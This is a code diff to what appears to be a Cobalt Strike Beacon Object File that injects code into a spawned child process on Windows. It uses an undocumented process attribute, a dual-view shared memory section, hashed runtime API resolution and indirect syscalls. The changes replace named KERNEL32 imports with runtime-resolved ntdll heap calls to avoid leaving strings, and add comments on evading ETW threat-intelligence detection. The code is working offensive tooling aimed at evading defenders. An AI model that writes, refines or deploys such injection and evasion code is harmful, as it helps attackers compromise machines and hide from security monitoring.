@@ -3,7 +3,7 @@
  *               cross-process CFG registration.
  *
  * Novel primitive chain discovered through original reverse engineering
- * on Windows 11 Pro Insider Preview Build 29716:
+ * on Windows 11 Pro Insider Preview Build 29728:
  *
  *   1. PROC_THREAD_ATTRIBUTE_COMPONENT_FILTER (0x0002001D) gated
  *      process creation -- undocumented attribute that enables child
@@ -58,19 +58,13 @@ typedef void (WINAPI *FN_DeleteAttrList)(PVOID);
 typedef BOOL (WINAPI *FN_SetCfgTargets)(HANDLE, PVOID, SIZE_T, ULONG, PVOID);
 
 /* ======================================================================
- * DFR -- only benign KERNEL32 helpers remain in the symbol table.
- * All NT/sensitive APIs resolved at runtime via PEB walk + DJB2 hash.
+ * Heap helpers -- resolved at runtime, zero string residue.
+ * Uses ntdll RtlAllocateHeap / RtlFreeHeap to avoid KERNEL32$ imports.
  * ====================================================================== */
 
-#ifdef TEST
-#  define KERNEL32$GetProcessHeap       GetProcessHeap
-#  define KERNEL32$HeapAlloc            HeapAlloc
-#  define KERNEL32$HeapFree             HeapFree
-#else
-DECLSPEC_IMPORT HANDLE  WINAPI KERNEL32$GetProcessHeap(void);
-DECLSPEC_IMPORT LPVOID  WINAPI KERNEL32$HeapAlloc(HANDLE, DWORD, SIZE_T);
-DECLSPEC_IMPORT BOOL    WINAPI KERNEL32$HeapFree(HANDLE, DWORD, LPVOID);
-#endif
+typedef HANDLE (WINAPI *FN_GetProcessHeap)(void);
+typedef PVOID  (WINAPI *FN_RtlAllocateHeap)(PVOID, ULONG, SIZE_T);
+typedef BOOL   (WINAPI *FN_RtlFreeHeap)(PVOID, ULONG, PVOID);
 
 /* ======================================================================
  * Infrastructure headers (order matters: resolve -> spoof -> syscall)
@@ -150,6 +144,12 @@ void go(char *args, int len)
     g_init = 0;
     return;
 #else
+    /* ---- Null-args guard (must precede all logic) ------------------- */
+    if (!args || len < 4) {
+        BeaconPrintf(CALLBACK_ERROR, "no args");
+        g_init = 0; return;
+    }
+
     /* ---- Local variables -------------------------------------------- */
     datap               parser;
     char               *targetA   = NULL;
@@ -176,6 +176,11 @@ void go(char *args, int len)
     FN_UpdateAttr       pUpdateAttr      = NULL;
     FN_DeleteAttrList   pDeleteAttrList  = NULL;
     FN_SetCfgTargets    pSetCfgTargets   = NULL;
+
+    /* Heap helpers (resolved at runtime, no DFR symbols) */
+    FN_GetProcessHeap      pGetProcessHeap  = NULL;
+    FN_RtlAllocateHeap     pRtlAllocateHeap = NULL;
+    FN_RtlFreeHeap         pRtlFreeHeap     = NULL;
 
     HANDLE              heap      = NULL;
     HANDLE              hSection  = NULL;
@@ -254,6 +259,15 @@ void go(char *args, int len)
         g_init = 0; return;
     }
 
+    /* ---- Heap helpers (ntdll + kernel32, no DFR strings) ------------ */
+    pGetProcessHeap  = (FN_GetProcessHeap)resolve_export(k32_base, H_GetProcessHeap);
+    pRtlAllocateHeap = (FN_RtlAllocateHeap)resolve_export(ntdll_base, H_RtlAllocateHeap);
+    pRtlFreeHeap     = (FN_RtlFreeHeap)resolve_export(ntdll_base, H_RtlFreeHeap);
+    if (!pGetProcessHeap || !pRtlAllocateHeap || !pRtlFreeHeap) {
+        BeaconPrintf(CALLBACK_ERROR, "heap resolve failed");
+        g_init = 0; return;
+    }
+
     /* ---- Parse operator arguments ----------------------------------- */
     BeaconDataParse(&parser, args, len);
     targetA   = BeaconDataExtract(&parser, &targetLen);
@@ -273,7 +287,7 @@ void go(char *args, int len)
         targetW[i] = (wchar_t)(unsigned char)targetA[i];
     targetW[i] = L'\0';
 
-    heap = KERNEL32$GetProcessHeap();
+    heap = pGetProcessHeap();
     if (!heap) {
         BeaconPrintf(CALLBACK_ERROR, "heap unavailable");
         g_init = 0; return;
@@ -294,7 +308,7 @@ void go(char *args, int len)
         g_init = 0; return;
     }
 
-    attrList = KERNEL32$HeapAlloc(heap, HEAP_ZERO_MEMORY, attrSize);
+    attrList = pRtlAllocateHeap(heap, HEAP_ZERO_MEMORY, attrSize);
     if (!attrList) {
         BeaconPrintf(CALLBACK_ERROR, "attr alloc failed");
         g_init = 0; return;
@@ -335,6 +349,14 @@ void go(char *args, int len)
      * MaximumProtection = PAGE_EXECUTE_READWRITE to support both RW
      * (local write) and RX (remote execute) views.  No single page is
      * ever simultaneously W+X (strict W^X).
+     *
+     * OPSEC: PAGE_EXECUTE_READWRITE (0x40) on NtCreateSection generates
+     * an ETW-TI event for the section creation.  This is architecturally
+     * required for the dual-view pattern (RW local + RX remote cannot be
+     * achieved with PAGE_EXECUTE_READ alone as MaximumProtection).  The
+     * trade-off is accepted: view-level W^X is maintained, and the
+     * alternative (ALLOCVM_REMOTE + WRITEVM_REMOTE) produces strictly
+     * more detectable ETW-TI events.
      * ================================================================== */
 
     secSize.QuadPart = SECTION_SIZE;
@@ -460,7 +482,7 @@ void go(char *args, int len)
     ISYSCALL1(&sc_NtClose, pi.hProcess);
     /* Free attribute list. */
     pDeleteAttrList(attrList);
-    KERNEL32$HeapFree(heap, 0, attrList);
+    pRtlFreeHeap(heap, 0, attrList);
     g_init = 0;
     return;
 
@@ -482,7 +504,7 @@ fail_child:
 fail_attr:
     if (attrList) {
         pDeleteAttrList(attrList);
-        KERNEL32$HeapFree(heap, 0, attrList);
+        pRtlFreeHeap(heap, 0, attrList);
     }
     g_init = 0;
 
